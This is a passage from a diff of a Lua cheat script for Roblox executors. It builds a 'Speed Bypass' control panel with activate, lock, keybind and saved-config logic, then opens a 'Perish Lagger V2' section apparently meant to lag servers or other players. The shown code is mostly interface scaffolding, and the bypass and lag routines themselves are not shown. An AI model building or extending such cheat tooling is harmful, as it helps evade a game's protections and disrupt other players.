+	local function saveCfg(mainFrame, power, extra)
+ local panelIsOpen = (_G.AceVisBypassPanelOpen == true)
+ pcall(function()
+ if main and main.Visible then panelIsOpen = true end
+ if mini and mini.Visible then panelIsOpen = true end
+ end)
+ local data = {
+ Power = tonumber(power) or 97000,
+ BgIndex = savedBgIndex,
+ Keybind = boundKey and boundKey.Name or "V",
+ PanelOpen = panelIsOpen,
+ Minimized = uiMinimized == true,
+ WantedActive = uiWantedActive == true or uiActive == true,
+ }
+ if type(extra) == "table" then
+ for k, v in pairs(extra) do data[k] = v end
+ end
+ if mainFrame and mainFrame.Parent then
+ local p = mainFrame.Position
+ data.Pos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ savedPos = data.Pos
+ _G.AceVisBypassPanelPosition = data.Pos
+ elseif type(_G.AceVisBypassPanelPosition) == "table" then
+ data.Pos = _G.AceVisBypassPanelPosition
+ elseif type(savedPos) == "table" then
+ data.Pos = savedPos
+ end
+ savedPanelOpen = data.PanelOpen == true
+ savedMinimized = data.Minimized == true
+ savedWantedActive = data.WantedActive == true
+ _G.AceVisBypassPanelOpen = savedPanelOpen
+ _G.AceVisBypassMinimized = savedMinimized
+ _G.AceVisBypassWantedActive = savedWantedActive
+ _G.AceVisBypassPower = data.Power
+ _G.AceSBPEnabled = savedWantedActive
+ pcall(function()
+ writefile(ConfigFile, game:GetService("HttpService"):JSONEncode(data))
+ end)
+ pcall(function() if saveAceConfig then saveAceConfig() end end)
+	end
+
+	local parent = (gethui and gethui()) or game:GetService("CoreGui")
+	pcall(function()
+ local old = parent:FindFirstChild("ZenonetopBypassGui")
+ if old then old:Destroy() end
+	end)
+
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "ZenonetopBypassGui"
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.Enabled = true
+	gui.DisplayOrder = 250
+	gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	pcall(function() gui.Parent = parent end)
+	if not gui.Parent then
+ local pg = (Players.LocalPlayer or game:GetService("Players").LocalPlayer):WaitForChild("PlayerGui")
+ gui.Parent = pg
+	end
+
+	local function corner(obj, r)
+ local c = Instance.new("UICorner")
+ c.CornerRadius = UDim.new(0, r or 8)
+ c.Parent = obj
+ return c
+	end
+	local function stroke(obj, col, th, tr)
+ local s = Instance.new("UIStroke")
+ s.Color = col or Color3.fromRGB(41, 128, 255)
+ s.Thickness = th or 1
+ s.Transparency = tr or 0.3
+ s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+ s.Parent = obj
+ return s
+	end
+
+	-- ===== FULL PANEL =====
+	local W, H = 230, 320
+	local main = Instance.new("Frame")
+	main.Name = "MainFrame"
+	main.Size = UDim2.fromOffset(W, H)
+	if type(savedPos) == "table" then
+ main.Position = UDim2.new(tonumber(savedPos.xs) or 0.5, tonumber(savedPos.xo) or -115, tonumber(savedPos.ys) or 0.35, tonumber(savedPos.yo) or 0)
+	else
+ main.Position = UDim2.new(0.5, -115, 0.35, 0)
+	end
+	main.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	main.BorderSizePixel = 0
+	main.Active = true
+	main.Visible = false
+	main.ClipsDescendants = true
+	main.Parent = gui
+	corner(main, 13)
+	stroke(main, Color3.fromRGB(39, 39, 39), 1.3)
+
+	-- Background image (Noxa-style)
+	local bgImg = Instance.new("ImageLabel", main)
+	bgImg.Name = "BgImage"
+	bgImg.Size = UDim2.new(1, 0, 1, 0)
+	bgImg.BackgroundTransparency = 1
+	bgImg.Image = "rbxassetid://" .. (BG_IDS[savedBgIndex] or BG_IDS[1])
+	bgImg.ScaleType = Enum.ScaleType.Crop
+	bgImg.ImageTransparency = 0.35
+	bgImg.ZIndex = 0
+	corner(bgImg, 13)
+
+	local header = Instance.new("Frame", main)
+	header.Size = UDim2.new(1, -6, 0, 31)
+	header.Position = UDim2.fromOffset(3, 3)
+	header.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	header.BackgroundTransparency = 0.15
+	header.BorderSizePixel = 0
+	header.ZIndex = 4
+	corner(header, 10)
+
+	local titleNoxa = Instance.new("TextLabel", header)
+	titleNoxa.Size = UDim2.fromOffset(36, 31)
+	titleNoxa.Position = UDim2.fromOffset(12, 0)
+	titleNoxa.BackgroundTransparency = 1
+	titleNoxa.Text = "VIS"
+	titleNoxa.TextColor3 = Color3.fromRGB(255, 255, 255)
+	titleNoxa.Font = Enum.Font.GothamBold
+	titleNoxa.TextSize = 12
+	titleNoxa.TextXAlignment = Enum.TextXAlignment.Left
+	titleNoxa.ZIndex = 6
+
+	local titleBypass = Instance.new("TextLabel", header)
+	titleBypass.Size = UDim2.fromOffset(70, 31)
+	titleBypass.Position = UDim2.fromOffset(44, 0)
+	titleBypass.BackgroundTransparency = 1
+	titleBypass.Text = "BYPASS"
+	titleBypass.TextColor3 = Color3.fromRGB(41, 128, 255)
+	titleBypass.Font = Enum.Font.GothamBold
+	titleBypass.TextSize = 12
+	titleBypass.TextXAlignment = Enum.TextXAlignment.Left
+	titleBypass.ZIndex = 6
+
+	-- LOCK ngay cạnh nút - (giống Ping Lagger: LOCK cạnh ⚙)
+	local lockBtn = Instance.new("TextButton", header)
+	lockBtn.Size = UDim2.fromOffset(48, 22)
+	lockBtn.Position = UDim2.new(1, -88, 0.5, -11)
+	lockBtn.BackgroundColor3 = Color3.fromRGB(25, 25, 28)
+	lockBtn.BorderSizePixel = 0
+	lockBtn.Text = "LOCK"
+	lockBtn.TextColor3 = Color3.fromRGB(180, 180, 190)
+	lockBtn.Font = Enum.Font.GothamBold
+	lockBtn.TextSize = 9
+	lockBtn.ZIndex = 8
+	lockBtn.AutoButtonColor = false
+	corner(lockBtn, 6)
+	stroke(lockBtn, Color3.fromRGB(48, 48, 48), 1)
+
+	local hideBtn = Instance.new("TextButton", header)
+	hideBtn.Size = UDim2.fromOffset(30, 22)
+	hideBtn.Position = UDim2.new(1, -36, 0.5, -11)
+	hideBtn.BackgroundColor3 = Color3.fromRGB(8, 8, 8)
+	hideBtn.BorderSizePixel = 0
+	hideBtn.Text = "-"
+	hideBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	hideBtn.Font = Enum.Font.GothamBold
+	hideBtn.TextSize = 16
+	hideBtn.ZIndex = 7
+	hideBtn.AutoButtonColor = false
+	corner(hideBtn, 7)
+	stroke(hideBtn, Color3.fromRGB(48, 48, 48), 1)
+
+	-- Keybind row
+	local keyRow = Instance.new("Frame", main)
+	keyRow.Size = UDim2.new(1, -18, 0, 28)
+	keyRow.Position = UDim2.fromOffset(9, 42)
+	keyRow.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	keyRow.BackgroundTransparency = 0.2
+	keyRow.BorderSizePixel = 0
+	keyRow.ZIndex = 4
+	corner(keyRow, 7)
+	stroke(keyRow, Color3.fromRGB(44, 44, 44), 1)
+
+	local kbLbl = Instance.new("TextLabel", keyRow)
+	kbLbl.Size = UDim2.fromOffset(28, 28)
+	kbLbl.Position = UDim2.fromOffset(10, 0)
+	kbLbl.BackgroundTransparency = 1
+	kbLbl.Text = "KB:"
+	kbLbl.TextColor3 = Color3.fromRGB(125, 125, 125)
+	kbLbl.Font = Enum.Font.GothamBold
+	kbLbl.TextSize = 9
+	kbLbl.ZIndex = 5
+
+	local kbButton = Instance.new("TextButton", keyRow)
+	kbButton.Size = UDim2.fromOffset(60, 22)
+	kbButton.Position = UDim2.fromOffset(40, 3)
+	kbButton.BackgroundColor3 = Color3.fromRGB(26, 26, 26)
+	kbButton.BorderSizePixel = 0
+	kbButton.Text = boundKey.Name
+	kbButton.TextColor3 = Color3.fromRGB(248, 248, 248)
+	kbButton.Font = Enum.Font.GothamBold
+	kbButton.TextSize = 10
+	kbButton.ZIndex = 6
+	corner(kbButton, 5)
+	stroke(kbButton, Color3.fromRGB(52, 52, 52), 1)
+
+	local bgLbl = Instance.new("TextLabel", keyRow)
+	bgLbl.Size = UDim2.fromOffset(28, 28)
+	bgLbl.Position = UDim2.new(0.5, 8, 0, 0)
+	bgLbl.BackgroundTransparency = 1
+	bgLbl.Text = "BG:"
+	bgLbl.TextColor3 = Color3.fromRGB(125, 125, 125)
+	bgLbl.Font = Enum.Font.GothamBold
+	bgLbl.TextSize = 9
+	bgLbl.ZIndex = 5
+
+	local bgButton = Instance.new("TextButton", keyRow)
+	bgButton.Size = UDim2.fromOffset(50, 22)
+	bgButton.Position = UDim2.new(1, -56, 0, 3)
+	bgButton.BackgroundColor3 = Color3.fromRGB(26, 26, 26)
+	bgButton.BorderSizePixel = 0
+	bgButton.Text = "#" .. tostring(savedBgIndex)
+	bgButton.TextColor3 = Color3.fromRGB(180, 210, 255)
+	bgButton.Font = Enum.Font.GothamBold
+	bgButton.TextSize = 10
+	bgButton.ZIndex = 6
+	corner(bgButton, 5)
+	stroke(bgButton, Color3.fromRGB(52, 52, 52), 1)
+
+	-- Status ring area
+	local ringInner = Instance.new("Frame", main)
+	ringInner.Size = UDim2.new(1, -20, 0, 110)
+	ringInner.Position = UDim2.fromOffset(10, 80)
+	ringInner.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	ringInner.BackgroundTransparency = 0.25
+	ringInner.BorderSizePixel = 0
+	ringInner.ZIndex = 4
+	corner(ringInner, 12)
+	stroke(ringInner, Color3.fromRGB(40, 40, 48), 1)
+
+	local statusLabel = Instance.new("TextLabel", ringInner)
+	statusLabel.Size = UDim2.new(1, 0, 0, 14)
+	statusLabel.Position = UDim2.fromOffset(0, 8)
+	statusLabel.BackgroundTransparency = 1
+	statusLabel.Text = "OFFLINE"
+	statusLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+	statusLabel.Font = Enum.Font.GothamBold
+	statusLabel.TextSize = 10
+	statusLabel.ZIndex = 5
+
+	local powerText = Instance.new("TextLabel", ringInner)
+	powerText.Size = UDim2.new(1, 0, 0, 36)
+	powerText.Position = UDim2.fromOffset(0, 24)
+	powerText.BackgroundTransparency = 1
+	powerText.Text = "97K"
+	powerText.TextColor3 = Color3.fromRGB(255, 255, 255)
+	powerText.Font = Enum.Font.GothamBlack
+	powerText.TextSize = 28
+	powerText.ZIndex = 5
+
+	local timerText = Instance.new("TextLabel", ringInner)
+	timerText.Size = UDim2.new(1, 0, 0, 12)
+	timerText.Position = UDim2.fromOffset(0, 60)
+	timerText.BackgroundTransparency = 1
+	timerText.Text = "00:00"
+	timerText.TextColor3 = Color3.fromRGB(106, 106, 106)
+	timerText.Font = Enum.Font.Gotham
+	timerText.TextSize = 10
+	timerText.ZIndex = 5
+
+	local powerBox = Instance.new("TextBox", ringInner)
+	powerBox.Size = UDim2.new(1, -14, 0, 22)
+	powerBox.Position = UDim2.new(0, 7, 1, -28)
+	powerBox.BackgroundColor3 = Color3.fromRGB(7, 7, 7)
+	powerBox.BorderSizePixel = 0
+	powerBox.ClearTextOnFocus = false
+	powerBox.Text = tostring(_G.AceVisBypassPower or 97000)
+	powerBox.TextColor3 = Color3.fromRGB(205, 205, 205)
+	powerBox.Font = Enum.Font.GothamBold
+	powerBox.TextSize = 11
+	powerBox.ZIndex = 6
+	corner(powerBox, 6)
+
+	local activateButton = Instance.new("TextButton", main)
+	activateButton.Size = UDim2.new(1, -18, 0, 40)
+	activateButton.Position = UDim2.fromOffset(9, 200)
+	activateButton.BackgroundColor3 = Color3.fromRGB(16, 16, 16)
+	activateButton.BorderSizePixel = 0
+	activateButton.Text = "ACTIVATE"
+	activateButton.TextColor3 = Color3.fromRGB(41, 128, 255)
+	activateButton.Font = Enum.Font.GothamBold
+	activateButton.TextSize = 12
+	activateButton.AutoButtonColor = false
+	activateButton.ZIndex = 5
+	corner(activateButton, 10)
+
+	local closeBtn = Instance.new("TextButton", main)
+	closeBtn.Size = UDim2.new(1, -18, 0, 28)
+	closeBtn.Position = UDim2.fromOffset(9, 250)
+	closeBtn.BackgroundColor3 = Color3.fromRGB(40, 10, 10)
+	closeBtn.BorderSizePixel = 0
+	closeBtn.Text = "CLOSE"
+	closeBtn.TextColor3 = Color3.fromRGB(255, 180, 180)
+	closeBtn.Font = Enum.Font.GothamBold
+	closeBtn.TextSize = 11
+	closeBtn.ZIndex = 5
+	corner(closeBtn, 8)
+
+	local discLbl = Instance.new("TextLabel", main)
+	discLbl.Size = UDim2.new(1, 0, 0, 22)
+	discLbl.Position = UDim2.fromOffset(0, 288)
+	discLbl.BackgroundTransparency = 1
+	discLbl.Text = "ZENONETOP · Speed Bypass"
+	discLbl.TextColor3 = Color3.fromRGB(160, 160, 170)
+	discLbl.Font = Enum.Font.GothamBold
+	discLbl.TextSize = 11
+	discLbl.ZIndex = 5
+
+	-- ===== MINI PANEL (nút -) =====
+	local mini = Instance.new("Frame", gui)
+	mini.Name = "MiniFrame"
+	mini.Size = UDim2.fromOffset(230, 92)
+	mini.Position = main.Position
+	mini.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	mini.BorderSizePixel = 0
+	mini.Active = true
+	mini.Visible = false
+	mini.ClipsDescendants = true
+	mini.ZIndex = 40
+	corner(mini, 13)
+	stroke(mini, Color3.fromRGB(39, 39, 39), 1.3)
+
+	local miniBg = Instance.new("ImageLabel", mini)
+	miniBg.Size = UDim2.new(1, 0, 1, 0)
+	miniBg.BackgroundTransparency = 1
+	miniBg.Image = bgImg.Image
+	miniBg.ScaleType = Enum.ScaleType.Crop
+	miniBg.ImageTransparency = 0.4
+	miniBg.ZIndex = 40
+	corner(miniBg, 13)
+
+	local miniHeader = Instance.new("Frame", mini)
+	miniHeader.Size = UDim2.new(1, -6, 0, 31)
+	miniHeader.Position = UDim2.fromOffset(3, 3)
+	miniHeader.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	miniHeader.BackgroundTransparency = 0.15
+	miniHeader.BorderSizePixel = 0
+	miniHeader.ZIndex = 42
+	corner(miniHeader, 10)
+
+	local miniTitle1 = Instance.new("TextLabel", miniHeader)
+	miniTitle1.Size = UDim2.fromOffset(36, 31)
+	miniTitle1.Position = UDim2.fromOffset(12, 0)
+	miniTitle1.BackgroundTransparency = 1
+	miniTitle1.Text = "VIS"
+	miniTitle1.TextColor3 = Color3.fromRGB(255, 255, 255)
+	miniTitle1.Font = Enum.Font.GothamBold
+	miniTitle1.TextSize = 11
+	miniTitle1.ZIndex = 44
+
+	local miniTitle2 = Instance.new("TextLabel", miniHeader)
+	miniTitle2.Size = UDim2.fromOffset(70, 31)
+	miniTitle2.Position = UDim2.fromOffset(44, 0)
+	miniTitle2.BackgroundTransparency = 1
+	miniTitle2.Text = "BYPASS"
+	miniTitle2.TextColor3 = Color3.fromRGB(41, 128, 255)
+	miniTitle2.Font = Enum.Font.GothamBold
+	miniTitle2.TextSize = 11
+	miniTitle2.ZIndex = 44
+
+	-- LOCK cạnh nút + (giống full panel)
+	local miniLock = Instance.new("TextButton", miniHeader)
+	miniLock.Size = UDim2.fromOffset(48, 22)
+	miniLock.Position = UDim2.new(1, -88, 0.5, -11)
+	miniLock.BackgroundColor3 = Color3.fromRGB(25, 25, 28)
+	miniLock.BorderSizePixel = 0
+	miniLock.Text = "LOCK"
+	miniLock.TextColor3 = Color3.fromRGB(180, 180, 190)
+	miniLock.Font = Enum.Font.GothamBold
+	miniLock.TextSize = 9
+	miniLock.ZIndex = 46
+	miniLock.AutoButtonColor = false
+	corner(miniLock, 6)
+	stroke(miniLock, Color3.fromRGB(48, 48, 48), 1)
+
+	local unhideBtn = Instance.new("TextButton", miniHeader)
+	unhideBtn.Size = UDim2.fromOffset(30, 22)
+	unhideBtn.Position = UDim2.new(1, -36, 0.5, -11)
+	unhideBtn.BackgroundColor3 = Color3.fromRGB(8, 8, 8)
+	unhideBtn.BorderSizePixel = 0
+	unhideBtn.Text = "+"
+	unhideBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	unhideBtn.Font = Enum.Font.GothamBold
+	unhideBtn.TextSize = 14
+	unhideBtn.ZIndex = 45
+	unhideBtn.AutoButtonColor = false
+	corner(unhideBtn, 7)
+	stroke(unhideBtn, Color3.fromRGB(48, 48, 48), 1)
+
+	local miniActivate = Instance.new("TextButton", mini)
+	miniActivate.Size = UDim2.new(1, -18, 0, 36)
+	miniActivate.Position = UDim2.fromOffset(9, 42)
+	miniActivate.BackgroundColor3 = Color3.fromRGB(16, 16, 16)
+	miniActivate.BorderSizePixel = 0
+	miniActivate.Text = "ACTIVATE"
+	miniActivate.TextColor3 = Color3.fromRGB(41, 128, 255)
+	miniActivate.Font = Enum.Font.GothamBold
+	miniActivate.TextSize = 11
+	miniActivate.AutoButtonColor = false
+	miniActivate.ZIndex = 42
+	corner(miniActivate, 10)
+
+	-- ===== STATE =====
+	local active = false
+	local locked = false
+	local forceSetLocked
+	local minimized = false
+	local startedAt = 0
+	local userWantedActive = false
+
+	local function formatPower(n)
+ n = tonumber(n) or 97000
+ if n >= 1000 then return string.format("%dK", math.floor(n / 1000 + 0.5)) end
+ return tostring(n)
+	end
+
+	local function syncActivateUI()
+ local label = active and "DEACTIVATE" or "ACTIVATE"
+ local bg = active and Color3.fromRGB(200, 0, 0) or Color3.fromRGB(16, 16, 16)
+ local tc = active and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(41, 128, 255)
+ activateButton.Text = label
+ activateButton.BackgroundColor3 = bg
+ activateButton.TextColor3 = tc
+ miniActivate.Text = label
+ miniActivate.BackgroundColor3 = bg
+ miniActivate.TextColor3 = tc
+ statusLabel.Text = active and "ONLINE" or "OFFLINE"
+ statusLabel.TextColor3 = active and Color3.fromRGB(80, 255, 120) or Color3.fromRGB(200, 200, 200)
+	end
+
+	-- setActive: bình thường — KHÔNG nhận diện brainrot / không auto OFF
+	local function setActive(state, fromUser)
+ state = state and true or false
+ local panelOpen = (main.Visible or mini.Visible) and true or false
+ if fromUser then
+ userWantedActive = state
+ uiWantedActive = state
+ end
+ local shouldRun = state and panelOpen
+ active = shouldRun
+ uiActive = shouldRun
+ if active then
+ startedAt = os.clock()
+ local n = math.clamp(tonumber(powerBox.Text) or 97000, 1, 999999)
+ startBypass(n)
+ else
+ stopBypass()
+ timerText.Text = "00:00"
+ end
+ syncActivateUI()
+ -- Lưu trạng thái ON/OFF + panel
+ pcall(function() saveCfg(main, powerBox.Text) end)
+	end
+
+	local function applyBg(idx)
+ savedBgIndex = math.clamp(tonumber(idx) or 1, 1, #BG_IDS)
+ local id = BG_IDS[savedBgIndex]
+ bgImg.Image = "rbxassetid://" .. id
+ miniBg.Image = bgImg.Image
+ bgButton.Text = "#" .. tostring(savedBgIndex)
+ saveCfg(main, powerBox.Text)
+	end
+
+	local function setMinimized(on)
+ minimized = on and true or false
+ uiMinimized = minimized
+ if minimized then
+ mini.Position = main.Position
+ main.Visible = false
+ mini.Visible = true
+ else
+ main.Position = mini.Position
+ mini.Visible = false
+ main.Visible = true
+ end
+ _G.AceVisBypassPanelOpen = true
+ pcall(function() saveCfg(main, powerBox.Text) end)
+	end
+
+	-- Events
+	activateButton.MouseButton1Click:Connect(function()
+ setActive(not (userWantedActive or active), true)
+	end)
+	miniActivate.MouseButton1Click:Connect(function()
+ setActive(not (userWantedActive or active), true)
+	end)
+
+	powerBox.FocusLost:Connect(function()
+ local n = math.clamp(tonumber(powerBox.Text) or 97000, 1, 999999)
+ powerBox.Text = tostring(n)
+ powerText.Text = formatPower(n)
+ _G.AceVisBypassPower = n
+ saveCfg(main, n)
+ if active then startBypass(n) end
+	end)
+
+	kbButton.MouseButton1Click:Connect(function()
+ waitingForKey = true
+ kbButton.Text = "..."
+	end)
+
+	bgButton.MouseButton1Click:Connect(function()
+ applyBg((savedBgIndex % #BG_IDS) + 1)
+	end)
+
+	local function syncLockUI()
+ local t = locked and "UNLOCK" or "LOCK"
+ local bg = locked and Color3.fromRGB(80, 30, 30) or Color3.fromRGB(30, 30, 30)
+ lockBtn.Text = t
+ lockBtn.BackgroundColor3 = bg
+ miniLock.Text = t
+ miniLock.BackgroundColor3 = bg
+	end
+	lockBtn.MouseButton1Click:Connect(function()
+ forceSetLocked(not locked)
+ pcall(function() saveCfg(main, powerBox and powerBox.Text or "97000") end)
+	end)
+	miniLock.MouseButton1Click:Connect(function()
+ forceSetLocked(not locked)
+ pcall(function() saveCfg(main, powerBox and powerBox.Text or "97000") end)
+	end)
+	-- Double-check: nếu UI báo UNLOCK mà vẫn locked=true → bấm lại force
+	_G.AceSetVisBypassLock = function(on)
+ forceSetLocked(on)
+	end
+
+	hideBtn.MouseButton1Click:Connect(function() setMinimized(true) end)
+	unhideBtn.MouseButton1Click:Connect(function() setMinimized(false) end)
+
+	-- Drag (main + mini) — riêng lock Speed Bypass, không dính St.guiLock
+	-- Kéo bằng header / vùng trống; Unlock phải kéo được ngay
+	local function makeDrag(frame)
+ local dragging, dragStart, startPos = false, nil, nil
+ local UIS_ = UserInputService or UIS or game:GetService("UserInputService")
+ local function isInteractive(obj)
+ while obj and obj ~= frame do
+ if obj:IsA("TextBox") then return true end
+ if obj:IsA("GuiButton") then
+ local n = tostring(obj.Name or "")
+ -- cho phép kéo nếu bấm vào vùng không phải nút chức năng quan trọng
+ if n == "LockBtn" or n == "MiniLock" or n == "CloseBtn" or n == "HideBtn"
+ or n == "UnhideBtn" or n == "ActivateBtn" or n == "KbBtn" or n == "BgBtn" then
+ return true
+ end
+ -- TextButton con khác (level...) cũng không bắt đầu drag
+ return true
+ end
+ obj = obj.Parent
+ end
+ return false
+ end
+ -- Header drag handle: top 36px luôn kéo được khi unlock
+ local dragPad = frame:FindFirstChild("DragPad")
+ if not dragPad then
+ dragPad = Instance.new("TextButton")
+ dragPad.Name = "DragPad"
+ dragPad.Size = UDim2.new(1, -100, 0, 36)
+ dragPad.Position = UDim2.new(0, 0, 0, 0)
+ dragPad.BackgroundTransparency = 1
+ dragPad.Text = ""
+ dragPad.ZIndex = 50
+ dragPad.AutoButtonColor = false
+ dragPad.Parent = frame
+ end
+ local function beginDrag(input)
+ if locked then return end
+ if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then
+ return
+ end
+ dragging = true
+ dragStart = input.Position
+ startPos = frame.Position
+ end
+ dragPad.InputBegan:Connect(beginDrag)
+ frame.InputBegan:Connect(function(input)
+ if locked then return end
+ if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then
+ return
+ end
+ -- vùng trống (không nút) vẫn kéo
+ if isInteractive(input.Target) then return end
+ beginDrag(input)
+ end)
+ UIS_.InputChanged:Connect(function(input)
+ if not dragging then return end
+ if locked then
+ dragging = false
+ return
+ end
+ if input.UserInputType ~= Enum.UserInputType.MouseMovement and input.UserInputType ~= Enum.UserInputType.Touch then
+ return
+ end
+ local d = input.Position - dragStart
+ local np = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ frame.Position = np
+ if frame == main and mini then mini.Position = np end
+ if frame == mini and main then main.Position = np end
+ end)
+ UIS_.InputEnded:Connect(function(input)
+ if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then
+ return
+ end
+ if not dragging then return end
+ dragging = false
+ pcall(function()
+ local p = main and main.Position
+ if p then
+ savedPos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ _G.AceVisBypassPanelPosition = savedPos
+ end
+ saveCfg(main, powerBox and powerBox.Text or "97000")
+ end)
+ end)
+	end
+
+	forceSetLocked = function(on)
+ locked = on and true or false
+ _G.AceVisBypassLocked = locked
+ if type(St) == "table" then St.speedBypassLock = locked end
+ -- bảo đảm Active để nhận input sau unlock
+ pcall(function()
+ if main then main.Active = true end
+ if mini then mini.Active = true end
+ end)
+ pcall(syncLockUI)
+	end
+
+	makeDrag(main)
+	makeDrag(mini)
+
+	-- PC keybind
+	UserInputService.InputBegan:Connect(function(input, gpe)
+ if waitingForKey and input.UserInputType == Enum.UserInputType.Keyboard then
+ if input.KeyCode ~= Enum.KeyCode.Escape and input.KeyCode ~= Enum.KeyCode.Unknown then
+ boundKey = input.KeyCode
+ kbButton.Text = boundKey.Name
+ waitingForKey = false
+ saveCfg(main, powerBox.Text)
+ else
+ waitingForKey = false
+ kbButton.Text = boundKey.Name
+ end
+ return
+ end
+ if gpe then return end
+ if input.UserInputType == Enum.UserInputType.Keyboard and boundKey and input.KeyCode == boundKey then
+ -- chỉ toggle khi panel đang hiện (full hoặc mini)
+ if main.Visible or mini.Visible then
+ setActive(not (userWantedActive or active), true)
+ end
+ end
+	end)
+
+	-- Chỉ OFF khi ẩn panel — KHÔNG nhận diện brainrot / WalkSpeed
+	RunService.Heartbeat:Connect(function()
+ local panelOpen = main.Visible or mini.Visible
+ if not panelOpen then
+ if active then
+ active = false
+ stopBypass()
+ syncActivateUI()
+ end
+ end
+	end)
+
+	-- Timer
+	RunService.RenderStepped:Connect(function()
+ if active then
+ local elapsed = math.floor(os.clock() - startedAt)
+ timerText.Text = string.format("%02d:%02d", math.floor(elapsed / 60), elapsed % 60)
+ end
+	end)
+
+	local function setPanelVisible(on, opts)
+ on = on and true or false
+ opts = type(opts) == "table" and opts or {}
+ if not on then
+ -- Ẩn panel → OFF bypass + lưu PanelOpen=false
+ userWantedActive = false
+ uiWantedActive = false
+ if active then setActive(false, false) end
+ stopBypass()
+ active = false
+ uiActive = false
+ if main and main.Parent then
+ local p = (minimized and mini or main).Position
+ savedPos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ _G.AceVisBypassPanelPosition = savedPos
+ end
+ main.Visible = false
+ mini.Visible = false
+ minimized = false
+ uiMinimized = false
+ _G.AceVisBypassPanelOpen = false
+ syncActivateUI()
+ saveCfg(main, powerBox.Text, { PanelOpen = false, Minimized = false, WantedActive = false })
+ return
+ end
+ local sp = _G.AceVisBypassPanelPosition or savedPos
+ if type(sp) == "table" then
+ local pos = UDim2.new(tonumber(sp.xs) or 0.5, tonumber(sp.xo) or -115, tonumber(sp.ys) or 0.35, tonumber(sp.yo) or 0)
+ main.Position = pos
+ mini.Position = pos
+ end
+ local wantMini = opts.minimized == true or (opts.minimized == nil and savedMinimized == true and opts.fromLoad == true)
+ minimized = wantMini and true or false
+ uiMinimized = minimized
+ if minimized then
+ main.Visible = false
+ mini.Visible = true
+ else
+ main.Visible = true
+ mini.Visible = false
+ end
+ _G.AceVisBypassPanelOpen = true
+ pcall(function()
+ if gui then
+ gui.Enabled = true
+ gui.DisplayOrder = 250
+ if not gui.Parent then
+ local parent = (gethui and gethui()) or game:GetService("CoreGui")
+ gui.Parent = parent
+ end
+ end
+ end)
+ pcall(function()
+ saveCfg(main, powerBox and powerBox.Text or "97000", { PanelOpen = true, Minimized = minimized })
+ end)
+ -- Restore bypass nếu trước đó đang ON
+ if opts.restoreActive or (opts.fromLoad and savedWantedActive) then
+ userWantedActive = true
+ uiWantedActive = true
+ setActive(true, false)
+ end
+	end
+
+	_G.AceSetVisBypassPanelVisible = setPanelVisible
+	_G.AceToggleVisBypassPanel = function()
+ setPanelVisible(not (main.Visible or mini.Visible))
+	end
+
+	closeBtn.MouseButton1Click:Connect(function()
+ setPanelVisible(false)
+	end)
+
+	-- init
+	powerText.Text = formatPower(powerBox.Text)
+	applyBg(savedBgIndex)
+	syncActivateUI()
+	-- Tự hiện panel nếu lần trước không ẩn (PanelOpen=true)
+	-- No tự mở panel khi ON script — chỉ mở khi Settings Show Panel = true
+	_G.AceSetVisBypassLock = function(on)
+ locked = on and true or false
+ _G.AceVisBypassLocked = locked
+ pcall(syncLockUI)
+	end
+	-- sync lock từ St / _G (độc lập Lock UI menu)
+	pcall(function()
+ local wantLock = false
+ if type(St) == "table" and St.speedBypassLock then wantLock = true end
+ if _G.AceVisBypassLocked == true then wantLock = true end
+ locked = wantLock
+ syncLockUI()
+	end)
+	task.defer(function()
+ task.wait(0.15)
+ local wantOpen = false
+ pcall(function()
+ if type(St) == "table" and St.showSpeedBypassPanel == true then wantOpen = true end
+ end)
+ if wantOpen then
+ pcall(function()
+ setPanelVisible(true, { fromLoad = true, minimized = false, restoreActive = false })
+ end)
+ else
+ -- luôn ẩn khi load nếu user không ON show
+ pcall(function()
+ if main then main.Visible = false end
+ if mini then mini.Visible = false end
+ _G.AceVisBypassPanelOpen = false
+ saveCfg(main, powerBox and powerBox.Text or "97000", { PanelOpen = false })
+ end)
+ end
+	end)
+	print("[Vis] ZenonetopBypass panel loaded (Noxa-style + keybind + minimize + remember open)")
+end)
+
+
+
+-- ============================================================
+
+-- PERISH LAGGER V2 — isolated function scope (tránh 200 local limit)
+task.spawn(function()
+	local Players = game:GetService("Players")
+	local UserInputService = game:GetService("UserInputService")
+	local TweenService = game:GetService("TweenService")
+	local CoreGui = game:GetService("CoreGui")
+	local HttpService = game:GetService("HttpService")
+	local RunService = game:GetService("RunService")
+	local Stats = game:GetService("Stats")
+
+	local LP = Players.LocalPlayer
+	local PlayerGui = LP:WaitForChild("PlayerGui")
+	local ConfigFile = "ZenonetopPerishLaggerV2.json"
+
+	local NIVELES = {
+ Low = { poder = 23 },
+ Mid = { poder = 32 },
+ High = { poder = 70 },
+ Ultra = { poder = 90 },
+	}
+	local ORDER = { "Low", "Mid", "High", "Ultra" }
+
+	local keybind = Enum.KeyCode.M
+	local listeningForInput = false
+	local laggerActive = false
+	local lagThread = nil
+	local nivelActual = "Low"
+	local ventanaBloqueada = false
+
+	local C = {
+ BG = Color3.fromRGB(8, 0, 0),
+ Row = Color3.fromRGB(20, 4, 4),
+ Card = Color3.fromRGB(30, 6, 6),
+ Red = Color3.fromRGB(255, 20, 20),
